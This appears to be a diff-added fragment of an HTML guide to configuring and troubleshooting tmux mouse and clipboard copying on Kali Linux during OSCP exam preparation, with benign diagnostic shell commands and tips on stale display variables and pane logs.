+<p><strong>Mouse note:</strong> With <code>set -g mouse on</code> and the mouse bindings above, <b>dragging across ordinary shell output copies to tmux's buffer</b> when you release the button, and also attempts your desktop clipboard. Hold <kbd>Shift</kbd> while dragging if you want your terminal's native selection instead. Mouse-aware programs such as Vim and htop can intercept the event. <strong>If y/Y or mouse system copying is broken:</strong> first confirm lowercase <kbd>y</kbd> and <kbd>Ctrl+A</kbd> then <kbd>]</kbd> work. Check <code>tmux list-keys -T copy-mode-vi | grep ' Y '</code>, test the desktop clipboard <em>outside</em> tmux (see below), and reload <code>tmux source-file ~/.tmux.conf</code>. Terminal/SSH/VM shared clipboard support varies; a clipboard working on Kali does not automatically imply clipboard sharing with the Windows host.</p>
+<h4>Desktop clipboard 30-second diagnosis</h4>
+<pre class="ref-code"><code class="language-bash"># Check environment in the SAME terminal where tmux was started:
+printf 'Wayland=%s X11=%s Session=%s\n' "${WAYLAND_DISPLAY:-unset}" "${DISPLAY:-unset}" "${XDG_SESSION_TYPE:-unset}"
+command -v wl-copy wl-paste xclip || true
+# Test only harmless text:
+printf 'oscp-clipboard-test' | ~/bin/clipboard.sh copy
+~/bin/clipboard.sh paste; echo
+# Expected output: oscp-clipboard-test
+# Then inside tmux:
+tmux source-file ~/.tmux.conf
+# Mouse bindings and options:
+tmux show-options -g mouse
+tmux list-keys -T copy-mode-vi MouseDragEnd1Pane
+tmux list-keys -T copy-mode MouseDragEnd1Pane
+tmux list-keys -T root MouseDown2Pane
+# Test: print some text, drag over it in one pane, middle-click in another
+# Fallback: prefix [ ; v ; select ; y ; prefix ]
+
+tmux show-options -gw mode-keys   # -gw = global window option; expected: mode-keys vi
+tmux list-keys -T copy-mode-vi | grep -E '(^| )Y '
+tmux list-keys -T prefix | grep -E '(^| )Y '
+# Repeat: Ctrl+A [, move, v, select, Shift+Y, then desktop Paste.
+# If helper test fails, do NOT debug during exam: use y + Ctrl+A ].
+</code></pre>
+<p><b>Common failure:</b> tmux started before X11/Wayland was available may have outdated display variables in its server environment; inspect <code>tmux show-environment -g DISPLAY</code> and <code>tmux show-environment -g WAYLAND_DISPLAY</code>. Do not invent a <code>DISPLAY</code> value. Start a new tmux server from a working desktop terminal before exam day, or fix the server environment deliberately. If Kali is accessed through SSH or a VM, copying inside Kali does not necessarily reach the host computer.</p>
+<p><strong>Long output:</strong> <kbd>Ctrl+A</kbd> then <kbd>S</kbd> saves pane scrollback in <code>~/oscp/logs/</code> using this configuration. Pane logs may contain credentials, so keep them on approved local storage. This is different from selecting and copying text.</p>
+
+</details>
